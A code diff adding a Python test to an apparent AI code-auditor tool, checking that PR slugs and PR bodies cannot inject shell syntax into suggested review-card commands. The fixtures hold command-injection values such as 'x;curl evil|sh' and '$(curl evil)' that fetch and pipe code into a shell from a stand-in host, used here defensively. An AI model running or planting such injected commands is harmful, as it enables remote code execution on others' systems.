@@ -790,6 +790,41 @@ def test_synthesized_harness_command_uses_shlex_quote_and_avoids_cross_repo_coll
     assert "--why" in tokens and "--rationale" not in tokens
 
 
+def test_card_actions_never_carry_shell_syntax_from_a_pr(tmp_path: Path) -> None:
+    """A PR's slug, or a command in its body, can't put live shell syntax in the action a card says to run."""
+    import shlex
+    from dataclasses import replace
+
+    slug = "smk762/x;curl evil|sh"
+    held = replace(_pr(7), slug=slug)
+    add = "ai-audit harness-change add --component guard --metric m"
+    bodies = {
+        80: f'{add} --change "$(curl evil)" --why=`id`',
+        81: f"{add} --change x; curl evil | sh",
+        82: f"{add} --change x && curl evil",
+        83: f"{add} --change $(curl evil)",
+        84: "ai-audit autonomy resume; curl evil",
+        85: "sudo systemctl restart x.service",
+        86: f"{add} --change 'unclosed",
+    }
+    merged = [_pr(n, state="merged", labels=(), body=body) for n, body in bodies.items()]
+    digest = build_digest(tmp_path, sources=FakeSources(open_prs=[held], merged_prs=merged))
+    cards = {c.item_id: c for c in digest.cards}
+
+    gh = {o.id: shlex.split(o.action) for o in cards["pr:ai-code-auditor#7"].options}
+    assert gh["approve_and_unblock"] == ["gh", "pr", "review", "7", "-R", slug, "--approve"]
+    assert gh["request_changes"] == ["gh", "pr", "review", "7", "-R", slug, "--request-changes", "-b", "<guidance>"]
+    assert gh["close_pr"] == ["gh", "pr", "close", "7", "-R", slug]
+
+    run = cards["harness:ai-code-auditor#80"].options[0]
+    assert run.id == "run_command"
+    assert "--change '$(curl evil)' '--why=`id`'" in run.action
+    for n in range(81, 87):
+        first = cards[f"harness:ai-code-auditor#{n}"].options[0]
+        assert first.id == "review_command", bodies[n]
+        assert "ai-audit" not in first.action and "curl" not in first.action and "systemctl" not in first.action
+
+
 def test_defer_without_fingerprint_stays_deferred_during_build_digest(tmp_path: Path) -> None:
     now = datetime(2026, 12, 26, 12, 0, tzinfo=UTC)
     chancellor_deferrals.defer_item(
